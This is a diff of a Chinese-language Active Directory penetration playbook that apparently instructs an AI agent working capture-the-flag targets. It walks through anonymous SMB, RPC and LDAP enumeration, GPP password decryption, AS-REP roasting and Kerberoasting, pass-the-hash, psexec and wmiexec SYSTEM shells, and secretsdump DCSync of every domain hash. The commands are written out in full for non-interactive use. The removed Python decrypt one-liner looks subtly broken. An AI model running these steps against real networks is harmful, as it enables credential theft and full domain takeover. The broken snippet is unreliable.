@@ -20,9 +20,9 @@ Pod 内部：`env | grep KUBERNETES`，读 `/var/run/secrets/kubernetes.io/servi
 ## Active Directory 域渗透与凭据链（AD pentest GPP SMB LDAP Kerberos）
 适用场景：目标只见 88/135/139/389/445（无 Web 端口），按以下顺序非交互推进，所有命令经 `bash_exec` 执行并显式 `timeout_sec<=120`（工具硬上限 120s，超时即整组杀进程，勿用交互式工具）。
 ① 匿名/空会话枚举：`smbclient -L //<ip>/ -N`（匿名列共享，SYSVOL/NETLOGON 存在即域控信号）；`rpcclient -U "" -N <ip> -c "enumdomusers; enumprivs; querydominfo"`（列域用户/权限）；`ldapsearch -x -H ldap://<ip> -s base -b "" namingContexts defaultNamingContext`（rootDSE 拿域名与命名上下文）；再 `ldapsearch -x -H ldap://<ip> -b "DC=x,DC=y" "(objectClass=person)" sAMAccountName memberOf` 匿名拉用户列表存 users.txt。
-② SYSVOL GPP 解密：`smbclient //<ip>/SYSVOL -N -c 'prompt off;recurse;ls'` 找 Groups.xml 等，`get` 下载后 `grep -o 'cpassword="[^"]*"'`；解密用 `impacket-gpp-decrypt <cpassword>` 或 `python_exec` 一行式：`from Crypto.Cipher import AES;import base64;print(AES.new(base64.b64decode('4O...公钥固定AES密钥'),AES.MODE_CBC,b'\x00'*16).decrypt(base64.b64decode('<cpassword>')+b'\x00'*16)[:-(lambda b:b[-1])(base64.b64decode('<cpassword>'))].decode())`（AES 公钥公开已知，MCBS+padding）。
-③ AS-REP Roast（无预认证）：`impacket-GetNPUsers <domain>/ -usersfile users.txt -no-pass -dc-ip <ip>`（-no-pass 强制非交互）；命中输出 `$krb5asrep$...` 存文件后 `john <hashfile> --wordlist=rockyou.txt` 或 `hashcat -m 18200` 离线爆破得明文。
-④ Kerberoasting：`impacket-GetUserSPNs <domain>/<user>:<pass> -request -dc-ip <ip>`（用②③所得凭据），输出 `krb5tgs` 票据同样 `john/hashcat -m 13100` 离线破解服务账户密码。
+② SYSVOL GPP 解密：`smbclient //<ip>/SYSVOL -N -c 'prompt off;recurse;ls'` 找 Groups.xml 等，`get` 下载后 `grep -o 'cpassword="[^"]*"'`；解密统一用镜像预装的 `impacket-gpp-decrypt "<cpassword>"`（AES 公钥公开已知，CBC+去 padding 即得明文）。
+③ AS-REP Roast（无预认证）：`impacket-GetNPUsers <domain>/ -usersfile users.txt -no-pass -dc-ip <ip>`（-no-pass 强制非交互）；命中输出 `$krb5asrep$...` 后：镜像内无 john/hashcat，如需轻量试探用 `python_exec` 写本地校验脚本（impacket Kerberos/HMAC-MD5 实现，对内网已搜候选短列表/常见弱口令比对，脚本内明令 ≤2000 次上限）；否则立即转向免爆破路径（GPP/LDAP 枚举/SYSVOL 文件/委派信息）。
+④ Kerberoasting：`impacket-GetUserSPNs <domain>/<user>:<pass> -request -dc-ip <ip>`（用②③所得凭据），输出 `krb5tgs` 票据同样不引 john/hashcat，按③的 `python_exec` ≤2000 次校验脚本或免爆破替代路径处理。
 ⑤ 哈希传递与控域收割：`impacket-smbclient <domain>/<user>@<ip> -hashes :<NT>` 先验证；`impacket-psexec <domain>/<user>@<dc_ip> -hashes :<NT>`（SYSTEM shell 非交互单条命令式执行 `type C:\\Users\\Administrator\\Desktop\\flag.txt` 等）；`impacket-wmiexec` 同参替代；`impacket-secretsdump <domain>/<user>@<dc_ip> -hashes :<NT>` 直拉 SAM/NTDS.dit/DCSync 全域哈希。
 ⑥ 多 Flag 联动：任一步拿到 hash/明文立即 `secretsdump` 横向拉全库哈希 → psexec/wmiexec 逐台打 `type flag*` 收割；每收一 Flag 调 `query_ledger(section="flags")` 防重复提交，凭证与出处记 `fact`。
 
